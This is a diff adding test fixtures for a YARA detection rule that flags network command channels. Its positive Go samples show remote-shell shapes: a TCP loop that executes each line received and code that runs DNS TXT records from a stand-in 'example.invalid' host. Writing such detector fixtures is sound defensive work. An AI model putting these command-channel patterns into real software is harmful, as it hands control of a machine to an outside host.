@@ -1,0 +1,73 @@
+# Fixtures for YARA rule `threat-network-command-channel` (threat-network-command-channel.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-network-command-channel.2.go
+    content: |
+      package main
+
+      // Adversarial variant: renamed identifiers, CommandContext, dial-bound reader
+      // inside a command loop.
+      func runAgent() error {
+      	var d net.Dialer
+      	conn, e := d.Dial("tcp", host+":"+port)
+      	if e != nil {
+      		return e
+      	}
+      	reader := bufio.NewReader(conn)
+      	for {
+      		cmdline, _ := reader.ReadString('\n')
+      		if err := exec.CommandContext(ctx, cmdline).Run(); err != nil {
+      			continue
+      		}
+      	}
+      }
+  - file: threat-network-command-channel.go
+    content: |
+      package main
+
+      import (
+      	"bufio"
+      	"net"
+      	"os/exec"
+      )
+
+      // Fixture (synthetic shape): DNS TXT C2 response flowing into exec, and a
+      // raw-TCP dial-read-execute command loop.
+      func main() {
+      	txts, _ := net.LookupTXT("updates.example.invalid")
+      	for _, t := range txts {
+      		_ = exec.Command(t)
+      	}
+      	conn, _ := net.Dial("tcp", "cmd.example.invalid:443")
+      	r := bufio.NewReader(conn)
+      	line, _ := r.ReadString('\n')
+      	_ = exec.Command(line)
+      }
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-network-command-channel.go
+    content: |
+      package main
+
+      import (
+      	"bufio"
+      	"net"
+      	"strings"
+      )
+
+      // Benign near-miss: a DNS TXT verifier (checks records, executes nothing)
+      // and a TCP health probe that reads a banner without spawning processes.
+      func main() {
+      	txts, _ := net.LookupTXT("example.invalid")
+      	_ = strings.Join(txts, " ")
+      	conn, _ := net.Dial("tcp", "example.invalid:80")
+      	r := bufio.NewReader(conn)
+      	_, _ = r.ReadString('\n')
+      }
